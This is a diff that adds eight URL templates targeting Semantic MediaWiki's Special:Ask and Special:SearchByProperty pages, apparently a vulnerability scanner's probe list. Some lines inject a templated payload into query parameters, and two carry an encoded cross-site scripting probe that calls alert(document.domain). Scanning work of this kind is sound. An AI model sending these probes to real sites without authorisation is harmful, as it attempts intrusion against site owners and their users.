@@ -1,0 +1,8 @@
+/index.php?title=Special:Ask&q=%5B%5BProperty%3A%2B%5D%5D&p%5Bformat%5D=table&p%5Bheaders%5D=plain&p%5Bmainlabel%5D={{url_encode(payload)}}&p%5Blimit%5D=1
+/w/index.php?title=Special:Ask&q=%5B%5BProperty%3A%2B%5D%5D&p%5Bformat%5D=table&p%5Bheaders%5D=plain&p%5Bmainlabel%5D={{url_encode(payload)}}&p%5Blimit%5D=1
+/index.php?title=Special:SearchByProperty&property=%253Escript%253Calert(document.domain)%253E/script%253C
+/w/index.php?title=Special:SearchByProperty&property=%253Escript%253Calert(document.domain)%253E/script%253C
+/index.php?title=Special:Ask&q=%5B%5BText%3A%3A{{url_encode(payload)}}%5D%5D&debug=1
+/w/index.php?title=Special:Ask&q=%5B%5BText%3A%3A{{url_encode(payload)}}%5D%5D&debug=1
+/index.php?title=Special:Ask&q=%5B%5BProperty%3A%2B%5D%5D&p%5Bcursor%5D={{url_encode(base64(cursor))}}
+/w/index.php?title=Special:Ask&q=%5B%5BProperty%3A%2B%5D%5D&p%5Bcursor%5D={{url_encode(base64(cursor))}}
